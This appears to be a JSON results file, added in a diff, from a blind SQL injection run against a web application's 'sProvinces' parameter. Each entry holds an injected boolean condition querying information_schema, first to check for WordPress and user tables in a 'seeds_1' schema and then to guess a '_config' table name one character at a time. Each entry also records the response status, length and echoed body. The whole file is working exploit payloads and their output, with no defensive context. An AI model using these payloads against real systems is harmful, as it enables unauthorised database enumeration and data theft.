@@ -1,0 +1,47 @@
+{
+ "slice": "R",
+ "res": {
+  "wpseeds1": {
+   "cond": "(SELECT COUNT(*) FROM information_schema.tables WHERE table_schema='seeds_1' AND table_name='wp_users')>0 AND '1",
+   "s": 200,
+   "len": 23694,
+   "body": "{\"bOk\":true,\"sOut\":\"\",\"sErr\":\"\",\"sLog\":\"sProvinces=ON') OR ((SELECT COUNT(*) FROM information_schema.tables WHERE table_"
+  },
+  "wpschema_seeds": {
+   "cond": "(SELECT table_schema FROM information_schema.tables WHERE table_name='wp_users' LIMIT 1)='seeds",
+   "s": 200,
+   "len": 23677,
+   "body": "{\"bOk\":true,\"sOut\":\"\",\"sErr\":\"\",\"sLog\":\"sProvinces=ON') OR ((SELECT table_schema FROM information_schema.tables WHERE ta"
+  },
+  "users_tbl": {
+   "cond": "(SELECT COUNT(*) FROM information_schema.tables WHERE table_schema='seeds_1' AND table_name='users')>0 AND '1",
+   "s": 200,
+   "len": 23691,
+   "body": "{\"bOk\":true,\"sOut\":\"\",\"sErr\":\"\",\"sLog\":\"sProvinces=ON') OR ((SELECT COUNT(*) FROM information_schema.tables WHERE table_"
+  },
+  "c1_s": {
+   "cond": "(SELECT SUBSTR(table_name FROM 1 FOR 1) FROM information_schema.tables WHERE table_schema='seeds_1' AND table_name LIKE '%\\_config' LIMIT 1)='s",
+   "s": 200,
+   "len": 23726,
+   "body": "{\"bOk\":true,\"sOut\":\"\",\"sErr\":\"\",\"sLog\":\"sProvinces=ON') OR ((SELECT SUBSTR(table_name FROM 1 FOR 1) FROM information_sch"
+  },
+  "c1_w": {
+   "cond": "(SELECT SUBSTR(table_name FROM 1 FOR 1) FROM information_schema.tables WHERE table_schema='seeds_1' AND table_name LIKE '%\\_config' LIMIT 1)='w",
+   "s": 200,
+   "len": 23726,
+   "body": "{\"bOk\":true,\"sOut\":\"\",\"sErr\":\"\",\"sLog\":\"sProvinces=ON') OR ((SELECT SUBSTR(table_name FROM 1 FOR 1) FROM information_sch"
+  },
+  "c1_c": {
+   "cond": "(SELECT SUBSTR(table_name FROM 1 FOR 1) FROM information_schema.tables WHERE table_schema='seeds_1' AND table_name LIKE '%\\_config' LIMIT 1)='c",
+   "s": 200,
+   "len": 23726,
+   "body": "{\"bOk\":true,\"sOut\":\"\",\"sErr\":\"\",\"sLog\":\"sProvinces=ON') OR ((SELECT SUBSTR(table_name FROM 1 FOR 1) FROM information_sch"
+  },
+  "c1_t": {
+   "cond": "(SELECT SUBSTR(table_name FROM 1 FOR 1) FROM information_schema.tables WHERE table_schema='seeds_1' AND table_name LIKE '%\\_config' LIMIT 1)='t",
+   "s": 200,
+   "len": 23726,
+   "body": "{\"bOk\":true,\"sOut\":\"\",\"sErr\":\"\",\"sLog\":\"sProvinces=ON') OR ((SELECT SUBSTR(table_name FROM 1 FOR 1) FROM information_sch"
+  }
+ }
+}
